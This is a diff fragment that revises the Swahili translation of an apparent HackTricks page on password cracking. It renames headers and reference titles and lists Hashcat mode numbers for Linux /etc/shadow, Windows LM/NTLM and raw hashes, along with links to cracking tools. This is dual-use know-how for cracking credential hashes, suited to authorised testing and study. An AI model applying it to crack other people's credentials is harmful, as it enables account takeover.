+Linganisha idadi ya makisio yanayopatikana na majaribio ya gharama nafuu zaidi ya sheria, kinyago na modeli zilizofunzwa kwa lengwa kabla ya kutenga bajeti kubwa zaidi. Modeli huzalisha makisio; Hashcat bado huyajaribu dhidi ya heshi.<sup>[[13]](#references)[[14]](#references)</sup>
 
 #### <span class="translation-source-anchor" id="hashcat-modes"></span>Modi za Hashcat
 
@@ -991,7 +991,7 @@ Linganisha idadi ya maneno teule yanayozalishwa na majaribio ya gharama nafuu za
 hashcat --example-hashes | grep -B1 -A2 "NTLM"
 ```
 
-Kuvunja Hash za Linux - faili la /etc/shadow
+Kuvunja heshi za Linux - faili ya /etc/shadow
 
 ```
  500 | md5crypt $1$, MD5(Unix)                          | Operating-Systems
@@ -1000,14 +1000,14 @@ Kuvunja Hash za Linux - faili la /etc/shadow
 1800 | sha512crypt $6$, SHA512(Unix)                    | Operating-Systems
 ```
 
-Kuvunja Hash za Windows
+Kuvunja heshi za Windows
 
 ```
 3000 | LM                                               | Operating-Systems
 1000 | NTLM                                             | Operating-Systems
 ```
 
-Kuvunja Hashi za Programu Zinazotumika Sana
+Kuvunja heshi za programu za kawaida
 
 ```
   900 | MD4                                              | Raw Hash
@@ -1023,21 +1023,21 @@ Kuvunja Hashi za Programu Zinazotumika Sana
 
 ## <span class="translation-source-anchor" id="references"></span>Marejeleo
 
-- [1] [Ndani ya GoBruteforcer: mipangilio chaguomsingi ya seva iliyozalishwa na AI, nywila dhaifu, na kampeni zinazolenga sarafu za kidijitali](https://research.checkpoint.com/2026/inside-gobruteforcer-ai-generated-server-defaults-weak-passwords-and-crypto-focused-campaigns/)
-- [2] [John the Ripper: `office2john.py`](https://github.com/openwall/john/blob/bleeding-jumbo/run/office2john.py)
-- [3] [Hash za mfano za Hashcat na modi za Microsoft Office](https://hashcat.net/wiki/doku.php?id=example_hashes)
-- [4] [Shambulio la combinator la Hashcat](https://hashcat.net/wiki/doku.php?id=combinator_attack)
-- [5] [Mipango ya urithi wa taarifa za uthibitishaji](https://pentestpartners.com/security-blog/estate-planning-of-credentials)
+- [1] [Ndani ya GoBruteforcer: mipangilio chaguomsingi ya seva iliyozalishwa na AI, manenosiri dhaifu, na kampeni zinazolenga kripto](https://research.checkpoint.com/2026/inside-gobruteforcer-ai-generated-server-defaults-weak-passwords-and-crypto-focused-campaigns/)
+- [2] [Msimbo chanzo wa kigeuzi cha John the Ripper `office2john.py`](https://github.com/openwall/john/blob/bleeding-jumbo/run/office2john.py)
+- [3] [Heshi za mfano za Hashcat na modi za Microsoft Office](https://hashcat.net/wiki/doku.php?id=example_hashes)
+- [4] [Shambulio la mchanganyiko la Hashcat](https://hashcat.net/wiki/doku.php?id=combinator_attack)
+- [5] [Upangaji wa mali za vitambulisho vya kuingia](https://pentestpartners.com/security-blog/estate-planning-of-credentials)
 - [6] [Hazina ya HashcatRosetta](https://github.com/bandrel/HashcatRosetta)
-- [7] [Utekelezaji wa debug-file wa Hashcat](https://github.com/hashcat/hashcat/blob/master/src/debugfile.c)
+- [7] [Utekelezaji wa faili ya utatuzi wa Hashcat](https://github.com/hashcat/hashcat/blob/master/src/debugfile.c)
 - [8] [Msaada wa mstari wa amri wa Hashcat](https://github.com/hashcat/hashcat/blob/master/docs/hashcat-help.md)
-- [9] [HashcatRosetta: Kusoma Jiwe la Rosetta la Uvunjaji wa Nywila](https://trustedsec.com/blog/hashcatrosetta-reading-the-rosetta-stone-of-password-cracking)
-- [10] [Hazina na matumizi ya PCFG Cracker](https://github.com/lakiw/pcfg_cracker)
-- [11] [Hazina na mwongozo wa mtumiaji wa OMEN](https://github.com/RUB-SysSec/OMEN)
-- [12] [Suala la awali la Spoonman na muundo wa kutengeneza kanuni](https://github.com/trustedsec/hate_crack/issues/169)
-- [13] [Hazina ya hate_crack na nyaraka za mashambulio](https://github.com/trustedsec/hate_crack)
-- [14] [Nini Kipya katika hate_crack Tangu 2.0](https://trustedsec.com/blog/whats-new-in-hate-crack-since-2-0)
-- [15] [Sera ya marudio ya LLM ya hate_crack](https://github.com/trustedsec/hate_crack/blob/main/hate_crack/llm.py)
-- [16] [Matumizi ya bkcrack](https://github.com/kimci86/bkcrack/blob/master/readme.md)
-- [17] [Mafunzo ya bkcrack kuhusu maandishi ya wazi yanayojulikana](https://github.com/kimci86/bkcrack/blob/master/example/tutorial.md)
+- [9] [HashcatRosetta: Kusoma Jiwe la Rosetta la Kuvunja Manenosiri](https://trustedsec.com/blog/hashcatrosetta-reading-the-rosetta-stone-of-password-cracking)
+- [10] [Hazina ya PCFG Cracker na jinsi ya kuitumia](https://github.com/lakiw/pcfg_cracker)
+- [11] [Hazina ya OMEN na mwongozo wa mtumiaji](https://github.com/RUB-SysSec/OMEN)
+- [12] [Ripoti ya awali ya tatizo la Spoonman na usanifu wa utohozi wa kanuni](https://github.com/trustedsec/hate_crack/issues/169)
+- [13] [Hazina ya hate_crack na nyaraka za mashambulizi](https://github.com/trustedsec/hate_crack)
+- [14] [Yaliyobadilika katika hate_crack tangu toleo la 2.0](https://trustedsec.com/blog/whats-new-in-hate-crack-since-2-0)
+- [15] [Sera ya hate_crack ya mahali pa kutuma LLM](https://github.com/trustedsec/hate_crack/blob/main/hate_crack/llm.py)
+- [16] [Jinsi ya kutumia bkcrack](https://github.com/kimci86/bkcrack/blob/master/readme.md)
+- [17] [Mafunzo ya bkcrack ya kutumia maandishi ya wazi yanayojulikana](https://github.com/kimci86/bkcrack/blob/master/example/tutorial.md)
 {{#include ../banners/hacktricks-training.md}}
